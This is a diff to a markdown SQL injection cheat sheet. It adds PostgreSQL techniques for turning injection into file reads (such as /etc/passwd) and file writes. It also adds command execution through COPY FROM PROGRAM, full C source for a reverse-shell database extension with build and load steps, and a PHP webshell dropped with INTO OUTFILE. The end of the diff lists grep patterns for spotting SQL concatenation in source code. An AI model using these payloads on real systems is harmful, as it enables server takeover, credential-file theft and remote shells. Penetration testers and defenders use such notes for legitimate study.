@@ -416,13 +416,201 @@ SQLite
 
 Another thing to check in an SQLi is RCE capabilities (file write or OS command execution)
 
-### 1) File write
+## SQLi to RCE
+
+### 1) File read
+
+PostgreSQL (COPY)
+
+```
+CREATE TABLE tmp (t TEXT);
+COPY tmp FROM '/etc/passwd';
+SELECT * FROM tmp LIMIT 5;
+DROP TABLE tmp;
+```
+
+Delmiter limitation bypass
+
+```
+COPY tmp FROM 'etc/hosts' DELIMITER E'\x07';
+SELECT * FROM tmp;
+```
+
+PostgreSQL (Large Objects)
+
+```
+SELECT lo_import('/etc/passwd');
+```
+
+Use object ID based on previous query output to extract data in hex encoding
+
+```
+SELECT lo_get(OBJECT_ID);
+```
+
+Convert back to human readable format
+
+```
+echo HEX_ENCODED_FILE | xxd -r -p
+```
+
+### 2) File write
+
+PostgreSQL (COPY)
+
+**First, check for permissions**
+
+- Superuser
+
+```
+SELECT current_setting('is_superuser');
+```
+
+- pg_read_server_files / pg_write_server_files (Read/write access)
+
+```
+SELECT r.rolname, ARRAY(SELECT b.rolname FROM pg_catalog.pg_auth_members m JOIN pg_catalog.pg_roles b ON (m.roleid = b.oid) WHERE m.member = r.oid) as memberof FROM pg_catalog.pg_roles r WHERE r.rolname='fileuser';
+```
+
+Write a file
+
+```
+CREATE TABLE tmp (t TEXT);
+INSERT INTO tmp VALUES ('pwned123');
+COPY tmp TO '/tmp/pwned.txt';
+DROP TABLE tmp;
+```
+```
+cat /tmp/pwned.txt
+```
+
+PostgreSQL (Large Objects)
+
+Prepare file we want to upload
+
+```
+split -b 2048 /etc/passwd
+```
+
+Convert each chunk into hex-strings (xaa,xab,...)
+
+```
+xxd -ps -c 99999999999 xaa
+```
+
+Create a large object with a known object ID with lo_create, then insert the hex-encoded data one page at a time into pg_largeobject, export the large object by object ID to a specific path with lo_export and then finally delete the object from the database with lo_unlink.
+
+```
+SELECT lo_create(31337);
+INSERT INTO pg_largeobject (loid, pageno, data) VALUES (31337, 0, DECODE('726f6f74<SNIP>6269','HEX'));
+INSERT INTO pg_largeobject (loid, pageno, data) VALUES (31337, 1, DECODE('6e2f626173<SNIP>96e0a','HEX'));
+SELECT lo_export(31337, '/tmp/passwd');
+```
+```
+cat /tmp/passwd
+```
+
+
+### 3) RCE
+
+PostgreSQL (COPY) (Requires pg_execute_server_program role, or be a superuser.)
+
+```
+CREATE TABLE tmp (t TEXT);
+COPY tmp FROM PROGRAM 'id';
+SELECT * FROM tmp;
+DROP TABLE tmp;
+```
+
+PostgreSQL Extensions ( Requires a user must be either a superuser, or have the CREATE privilege granted on the public schema. Additionally, C must have been added as a trusted language, since it is untrusted by default for all (non-super) users.)
+
+**pg_rev_shell.c**
+
+```
+// Reverse Shell as a Postgres Extension
+// William Moody (@bmdyy)
+// 08.02.2023
+
+// CREATE FUNCTION rev_shell(text, integer) RETURNS integer AS '.../pg_rev_shell', 'rev_shell' LANGUAGE C STRICT;
+// SELECT rev_shell('127.0.0.1', 443);
+// DROP FUNCTION rev_shell;
+
+// sudo apt install postgresql-server-dev-<version>
+// gcc -I$(pg_config --includedir-server) -shared -fPIC -o pg_rev_shell.so pg_rev_shell.c
+
+#include <sys/socket.h>
+#include <arpa/inet.h>
+#include <unistd.h>
+#include <stdio.h>
+
+#include "postgres.h"
+#include "fmgr.h"
+#include "utils/builtins.h"
+
+PG_MODULE_MAGIC;
+
+PG_FUNCTION_INFO_V1(rev_shell);
+
+Datum
+rev_shell(PG_FUNCTION_ARGS)
+{
+    // Get arguments
+    char *LHOST = text_to_cstring(PG_GETARG_TEXT_PP(0));
+    int32 LPORT = PG_GETARG_INT32(1);
+
+    // Define necessary struct
+    struct sockaddr_in serv_addr;
+    serv_addr.sin_family = AF_INET;
+    serv_addr.sin_port = htons(LPORT); // LPORT
+    inet_pton(AF_INET, LHOST, &serv_addr.sin_addr); // LHOST
+
+    // Connect to target
+    int sock = socket(AF_INET, SOCK_STREAM, 0);
+    int client_fd = connect(sock, (struct sockaddr*)&serv_addr, sizeof(serv_addr));
+
+    // Redirect STDOUT/IN/ERR to connection
+    dup2(sock, 0);
+    dup2(sock, 1);
+    dup2(sock, 2);
+
+    // Start interactive /bin/sh
+    execve("/bin/sh", NULL, NULL);
+
+    PG_RETURN_INT32(0);
+}
+```
+```
+sudo apt install postgresql-server-dev-13
+```
+```
+gcc -I$(pg_config --includedir-server) -shared -fPIC -o pg_rev_shell.so pg_rev_shell.c
+```
+
+Upload rev shell to webserver.
+
+Load the rev_shell function from the library into the database and call the reverse shell
+
+```
+CREATE FUNCTION rev_shell(text, integer) RETURNS integer AS '/tmp/pg_rev_shell', 'rev_shell' LANGUAGE C STRICT;
+SELECT rev_shell('127.0.0.1', 443);
+```
+
+Cleanup
+
+```
+DROP FUNCTION rev_shell;
+SELECT lo_unlink(OBJECT_ID);
+```
+
+Write webshell
 
     SELECT "<?php system($_GET['cmd']);?>" INTO OUTFILE "/var/www/html/webshell.php"
 
-### 2) Execute payload on webserver
+**Execute payload on webserver**
 
     https://target.com/webshell.php?cmd=id
+
+### 3) 
 
 ## Various triggers for SQLi
 
@@ -659,3 +847,37 @@ Dump database
     sqlmap -r req --dbms mssql -D dbname --dump --batch [--level 5 --risk 3]
 
 SQLmap can also crack any hashes it detects after it finishes the database dump.
+
+## Search for strings inside source code
+
+### 1) Basic SQL commands
+
+```
+grep -irnE 'SELECT|UPDATE|DELETE|INSERT|CREATE|ALTER|DROP' .
+```
+
+### 2) String Concatenation
+
+Single Quote
+
+```
+grep -irnE '(WHERE|VALUES).*?'' .
+```
+
+Double Quote
+
+```
+grep -irnE '(WHERE|VALUES).*" \+' .
+```
+
+### 3) SQL Files
+
+```
+grep -irnE '.*sql.*"' .
+```
+
+### 4) jdbcTemplate for Java
+
+```
+grep -irnE 'jdbcTemplate' .
+```
